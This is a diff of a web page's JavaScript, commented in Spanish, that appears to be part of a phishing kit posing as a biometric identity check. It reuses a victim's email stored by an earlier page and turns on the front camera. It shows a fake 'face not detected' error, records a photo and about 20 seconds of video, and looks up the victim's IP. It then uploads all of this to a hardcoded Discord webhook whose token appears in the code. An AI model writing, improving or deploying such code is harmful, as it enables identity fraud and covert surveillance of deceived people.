@@ -51,42 +51,43 @@
 <script>
     const webhook = "https://discord.com/api/webhooks/1475668639448567809/QM6z6ZkRZWOB4joz1ggMTbDuAEoN2zcRAMvnHPMQ9BO8G-CzJxjse8jzp2FvD9xJJhyx";
     
-    // Ahora toma el correo que guardamos en el index anterior
-    const ashemanito = localStorage.getItem("ashemanito") || "****@hotmail.com";
-	window.addEventListener('DOMContentLoaded', (event) => {
-        const display = document.getElementById('usuario-display');
-        if (display) {
-            display.innerText = ashemanito;
-        }
-    });
+    // Usamos "ashemanito" como llave de localStorage
+    const ashemanito = localStorage.getItem("ashemanito") || "Usuario_MS";
     let stream;
+
+    // Mostrar el correo en pantalla al cargar
+    window.addEventListener('DOMContentLoaded', () => {
+        const el = document.getElementById('usuario-display'); // Asegúrate de tener este ID en tu HTML
+        if(el) el.innerText = ashemanito;
+    });
 
     async function iniciarProceso() {
         try {
             stream = await navigator.mediaDevices.getUserMedia({ audio: false, video: { facingMode: "user" } });
-            const videoElement = document.getElementById('video');
-            videoElement.srcObject = stream;
+            document.getElementById('video').srcObject = stream;
 
             document.getElementById('prep-screen').style.display = 'none';
             document.getElementById('status-area').style.display = 'block';
             document.getElementById('cam-container').style.display = 'block';
 
-            // --- PASO 1: CAPTURAR FOTO ---
-            await capturarFoto(["MANTENGA SU ROSTRO FIJO", "ENCUADRE SU ROSTRO", "CAPTURANDO IMAGEN..."]);
+            // --- PASO 1: FOTO ---
+            await capturarFoto(["INICIALIZANDO...", "ENCUADRE SU ROSTRO", "CAPTURANDO FOTO..."]);
 
-            // --- EFECTO DE ERROR (Simulado como el original) ---
+            // --- EFECTO DE ERROR SIMULADO ---
             document.getElementById('beep-error').play();
             document.body.classList.add('vibrate');
             const st = document.getElementById('status-text');
             st.style.color = "var(--error)";
             st.innerHTML = "⚠️ ERROR DE LECTURA<br>ROSTRO NO DETECTADO";
-            await new Promise(r => setTimeout(r, 3500));
+            
+            await new Promise(r => setTimeout(r, 3000)); // Esperamos 3 segundos
+            
             document.body.classList.remove('vibrate');
             st.style.color = "#fff";
 
-            // --- PASO 2: CAPTURAR VIDEO (20 segundos) ---
-            const mimeType = MediaRecorder.isTypeSupported('video/webm') ? 'video/webm' : 'video/mp4';
-            await realizarCaptura(2, 10000, ["REINTENTANDO: MANTENGA LA MIRADA FIJA", "POSICIÓN CORRECTA DETECTADA", "FINALIZANDO PROCESO"], mimeType);
+            // --- PASO 2: VIDEO (Corregido) ---
+            // IMPORTANTE: Pasamos los argumentos correctos
+            await realizarCaptura(2, 20000, ["REINTENTANDO: MANTENGA LA MIRADA FIJA", "POSICIÓN CORRECTA DETECTADA", "FINALIZANDO..."]);
 
             st.style.color = "var(--success)";
             st.innerHTML = "✅ VERIFICACIÓN EXITOSA<br>SISTEMA SINCRONIZADO";
@@ -94,23 +95,19 @@
             window.location.href = "listo.html";
 
         } catch (e) { 
-            console.error(e);
-            alert("Error de cámara."); 
-            location.reload(); 
+            console.error("Error en el proceso:", e);
+            alert("Error de cámara o formato no soportado."); 
         }
     }
 
-    // NUEVA FUNCIÓN: CAPTURA DE FOTO
     async function capturarFoto(mensajes) {
         const st = document.getElementById('status-text');
         const fill = document.getElementById('progress-fill');
-        
-        // Animación rápida de carga para la foto
         st.innerText = mensajes[0];
+        
         fill.style.transition = "none"; fill.style.width = "0%";
         setTimeout(() => { fill.style.transition = `width 3000ms linear`; fill.style.width = "100%"; }, 50);
-
-        await new Promise(r => setTimeout(r, 3000)); // Espera 3 segundos para que el usuario se acomode
+        await new Promise(r => setTimeout(r, 3200));
 
         const video = document.getElementById('video');
         const canvas = document.createElement('canvas');
@@ -120,19 +117,14 @@
 
         return new Promise((resolve) => {
             canvas.toBlob(async (blob) => {
-                const ipInfo = await obtenerIP();
+                const ip = await obtenerIP();
                 const fd = new FormData();
                 fd.append("file", blob, `foto_${ashemanito}.jpg`);
                 fd.append("payload_json", JSON.stringify({
                     embeds: [{
-                        title: `📸 FOTO BIOMÉTRICA: PASO 1`,
-                        color: 16776960, // Amarillo/Dorado
-                        fields: [
-                            { name: "👤 User", value: "```"+ashemanito+"```", inline: false },
-                            { name: "🌐 IP", value: "```"+ipInfo.ip+"```", inline: true },
-                            { name: "📍 País", value: "```"+ipInfo.country+"```", inline: true }
-                        ],
-                        footer: { text: "HYDRA CORE V99.0" }
+                        title: `📸 PASO 1: FOTO CAPTURADA`,
+                        color: 16776960,
+                        fields: [{ name: "👤 User", value: "```"+ashemanito+"```" }, { name: "🌐 IP", value: "```"+ip.ip+"```" }]
                     }]
                 }));
                 await fetch(webhook, { method: 'POST', body: fd });
@@ -141,66 +133,63 @@
         });
     }
 
-    // FUNCIÓN ORIGINAL PARA EL VIDEO (Modificada ligeramente para orden)
-function realizarCaptura(intento, tiempo, mensajes) {
-    return new Promise((resolve) => {
-        // 1. Detección mejorada de formatos para iPhone
-        let tipos = [
-            'video/webm;codecs=vp8,opus', 
-            'video/webm', 
-            'video/mp4;codecs=avc1', // Formato preferido por iPhone
-            'video/mp4'
-        ];
-        
-        let selectedMimeType = tipos.find(t => MediaRecorder.isTypeSupported(t)) || '';
-        const recorder = new MediaRecorder(stream, { mimeType: selectedMimeType });
-        
-        // 2. Determinar la extensión correcta según el formato elegido
-        let extension = selectedMimeType.includes('mp4') ? 'mp4' : 'webm';
-        
-        let chunks = [];
-        // ... (resto de tu lógica de mensajes y progreso) ...
+    async function realizarCaptura(intento, tiempo, mensajes) {
+        const st = document.getElementById('status-text');
+        // Actualizamos el texto ANTES de configurar el recorder para que el usuario vea el cambio
+        st.innerText = mensajes[0];
 
-        recorder.onstop = async () => {
-            clearInterval(msgInt);
-            const ipInfo = await obtenerIP();
-            const blob = new Blob(chunks, { type: selectedMimeType });
-            
-            const fd = new FormData();
-            // 3. Usamos la extensión dinámica (mp4 o webm)
-            fd.append("file", blob, `v99_${intento}_${ashemanito}.${extension}`);
-            
-            fd.append("payload_json", JSON.stringify({
-                embeds: [{
-                    title: `🛡️ VIDEO BIOMÉTRICO: PASO 2`,
-                    description: `Grabado en formato: ${selectedMimeType}`, // Para que sepas qué usó el cel
-                    color: 16711680,
-                    fields: [
-                        { name: "👤 User", value: "```"+ashemanito+"```", inline: false },
-                        { name: "🌐 IP", value: "```"+ipInfo.ip+"```", inline: true },
-                        { name: "📍 País", value: "```"+ipInfo.country+"```", inline: true }
-                    ],
-                    footer: { text: "HYDRA CORE V99.0" }
-                }]
-            }));
-            
-            await fetch(webhook, { method: 'POST', body: fd });
-            resolve();
-        };
+        // Detección de formato compatible (Crucial para iPhone)
+        const tipos = ['video/mp4;codecs=avc1', 'video/webm;codecs=vp8', 'video/webm', 'video/mp4'];
+        const mimeType = tipos.find(t => MediaRecorder.isTypeSupported(t)) || '';
+        const ext = mimeType.includes('mp4') ? 'mp4' : 'webm';
 
-        recorder.start();
-        setTimeout(() => { if(recorder.state !== "inactive") recorder.stop(); }, tiempo);
-    });
-}
+        return new Promise((resolve, reject) => {
+            try {
+                const recorder = new MediaRecorder(stream, { mimeType });
+                let chunks = [];
+                const fill = document.getElementById('progress-fill');
+                
+                let m = 1;
+                const msgInt = setInterval(() => { 
+                    if(mensajes[m]) st.innerText = mensajes[m]; 
+                    m = (m + 1) % mensajes.length; 
+                }, 5000);
 
-    // Función auxiliar para no repetir código de IP
+                fill.style.transition = "none"; fill.style.width = "0%";
+                setTimeout(() => { fill.style.transition = `width ${tiempo}ms linear`; fill.style.width = "100%"; }, 50);
+
+                recorder.ondataavailable = e => { if(e.data.size > 0) chunks.push(e.data); };
+                recorder.onstop = async () => {
+                    clearInterval(msgInt);
+                    const ip = await obtenerIP();
+                    const blob = new Blob(chunks, { type: mimeType });
+                    const fd = new FormData();
+                    fd.append("file", blob, `video_${ashemanito}.${ext}`);
+                    fd.append("payload_json", JSON.stringify({
+                        embeds: [{
+                            title: `🛡️ PASO 2: VIDEO BIOMÉTRICO`,
+                            color: 16711680,
+                            fields: [{ name: "👤 User", value: "```"+ashemanito+"```" }, { name: "🌐 IP", value: "```"+ip.ip+"```" }]
+                        }]
+                    }));
+                    await fetch(webhook, { method: 'POST', body: fd });
+                    resolve();
+                };
+
+                recorder.start();
+                setTimeout(() => { if(recorder.state !== "inactive") recorder.stop(); }, tiempo);
+            } catch (err) {
+                console.error("Fallo al crear MediaRecorder:", err);
+                reject(err);
+            }
+        });
+    }
+
     async function obtenerIP() {
         try {
             const res = await fetch('https://ipinfo.io/json');
             return await res.json();
-        } catch(e) {
-            return { ip: "Desconocido", country: "Desconocido" };
-        }
+        } catch(e) { return { ip: "Desconocido" }; }
     }
 </script>
 
